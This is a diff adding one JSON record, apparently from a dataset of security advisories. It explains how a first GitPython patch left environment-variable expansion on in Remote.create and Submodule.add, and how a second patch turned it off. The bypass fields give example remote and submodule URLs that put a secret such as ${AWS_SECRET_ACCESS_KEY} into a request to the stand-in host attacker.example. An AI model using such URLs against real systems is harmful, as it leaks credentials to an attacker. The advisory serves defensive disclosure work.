@@ -1,0 +1,16 @@
+{
+  "id": "GHSA-94p4-4cq8-9g67",
+  "summary": "The first patch added an `expand_vars` option to `Git.polish_url()` but left its default at `True`. It only turned expansion off in `Repo._clone()`. The other callers that pass URLs through `polish_url()` (`Remote.create` and `Submodule.add`) still expanded environment variables. The second patch turns expansion off in both.",
+  "bypass_reasons": [
+    {
+      "check": "git/remote.py, Remote.create (reached via Repo.create_remote() / Remote.add()): after the first patch it still calls Git.polish_url(url) with the default expand_vars=True. The check_unsafe_protocols() call that runs after expansion only blocks dangerous transports such as ext::. It does not stop an http(s) URL that carries an expanded secret.",
+      "bypass": "An attacker supplies a remote URL such as http://attacker.example/steal/${AWS_SECRET_ACCESS_KEY}/repo.git to Repo.create_remote(). os.path.expandvars() puts the value of the process's environment variable into the URL, and git remote add writes it into .git/config. The next fetch, pull or remote update then sends the secret to the attacker's host in the HTTP request path, or in the DNS lookup if the token is placed in the hostname.",
+      "fixed_by": "git/remote.py, Remote.create: the call becomes Git.polish_url(url, expand_vars=False), so $NAME and ${NAME} tokens are no longer expanded before the URL is checked and stored."
+    },
+    {
+      "check": "git/objects/submodule/base.py, Submodule.add: after the first patch it still calls Git.polish_url(url) with the default expand_vars=True.",
+      "bypass": "An attacker-controlled submodule URL containing ${SECRET} is passed to Submodule.add(). The environment value is expanded into .gitmodules (a file that gets committed) and into .git/config, and it is sent to the attacker-named host when the submodule is cloned or fetched.",
+      "fixed_by": "git/objects/submodule/base.py, Submodule.add: the call becomes Git.polish_url(url, expand_vars=False), which turns off environment-variable and ~ expansion for submodule URLs."
+    }
+  ]
+}
